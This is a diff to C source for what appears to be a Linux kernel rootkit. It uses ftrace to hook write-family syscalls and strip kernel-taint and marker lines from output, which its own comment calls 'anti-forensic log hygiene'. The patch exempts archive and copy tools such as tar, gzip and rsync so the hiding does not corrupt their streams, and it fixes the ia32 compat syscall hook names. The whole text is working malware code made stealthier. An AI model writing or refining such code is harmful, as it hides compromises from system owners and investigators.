@@ -809,6 +809,24 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
 }
 
 
+
+/* Archive/decompress tools shuttle arbitrary file bytes through pipes. The
+ * taint/marker line filters assume log-like text and used to corrupt such
+ * streams (tar/gzip extraction failed mid-archive once a chunk contained a
+ * hidden literal). Skip the content filters for these comms: the filter is
+ * anti-forensic log hygiene, not an enforcement boundary. */
+static notrace bool is_archive_comm(void)
+{
+    char comm[TASK_COMM_LEN];
+    get_task_comm(comm, current);
+    return !strncmp(comm, "gzip", 4) || !strncmp(comm, "gunzip", 6) ||
+           !strncmp(comm, "tar", 3) || !strncmp(comm, "xz", 2) ||
+           !strncmp(comm, "zstd", 4) || !strncmp(comm, "unzstd", 6) ||
+           !strncmp(comm, "lz4", 3) || !strncmp(comm, "cpio", 4) ||
+           !strncmp(comm, "bsdtar", 6) || !strncmp(comm, "pax", 3) ||
+           !strncmp(comm, "rsync", 5) || !strncmp(comm, "scp", 3);
+}
+
 static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
 {
     int fd;
@@ -951,11 +969,12 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     needs_taint_filter = buffer_has_taint(kernel_buf, count) &&
                          buf_is_text(kernel_buf, count) &&
                          is_kernel_log_output(kernel_buf, count) &&
-                         (fd <= 2 || is_pipe);
+                         (fd <= 2 || is_pipe) && !is_archive_comm();
     needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                buf_is_text(kernel_buf, count) &&
                                (is_fs_tool || is_pipe) &&
-                               (fd <= 2 || is_pipe || is_fs_tool);
+                               (fd <= 2 || is_pipe || is_fs_tool) &&
+                               !is_archive_comm();
 
     if (!needs_taint_filter && !needs_marker_filter) {
         kvfree(kernel_buf);
@@ -1084,11 +1103,12 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     needs_taint_filter = buffer_has_taint(kernel_buf, count) &&
                          buf_is_text(kernel_buf, count) &&
                          is_kernel_log_output(kernel_buf, count) &&
-                         (fd <= 2 || is_pipe);
+                         (fd <= 2 || is_pipe) && !is_archive_comm();
     needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                buf_is_text(kernel_buf, count) &&
                                (is_fs_tool || is_pipe) &&
-                               (fd <= 2 || is_pipe || is_fs_tool);
+                               (fd <= 2 || is_pipe || is_fs_tool) &&
+                               !is_archive_comm();
 
     if (!needs_taint_filter && !needs_marker_filter) {
         kvfree(kernel_buf);
@@ -1621,12 +1641,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_writev", hooked_writev32, &original_writev32),
 
     HOOK("__x64_sys_pwrite64", hooked_pwrite64, &original_pwrite64),
-    HOOK("__ia32_sys_pwrite64", hooked_pwrite64_ia32, &original_pwrite64_ia32),
+    HOOK("__ia32_sys_ia32_pwrite64", hooked_pwrite64_ia32, &original_pwrite64_ia32),
 
     HOOK("__x64_sys_pwritev", hooked_pwritev, &original_pwritev),
     HOOK("__x64_sys_pwritev2", hooked_pwritev2, &original_pwritev2),
-    HOOK("__ia32_sys_pwritev", hooked_pwritev_ia32, &original_pwritev_ia32),
-    HOOK("__ia32_sys_pwritev2", hooked_pwritev2_ia32, &original_pwritev2_ia32),
+    HOOK("__ia32_compat_sys_pwritev", hooked_pwritev_ia32, &original_pwritev_ia32),
+    HOOK("__ia32_compat_sys_pwritev2", hooked_pwritev2_ia32, &original_pwritev2_ia32),
 
     HOOK("__x64_sys_sendfile", hooked_sendfile, &original_sendfile),
     HOOK("__x64_sys_sendfile64", hooked_sendfile64, &original_sendfile64),
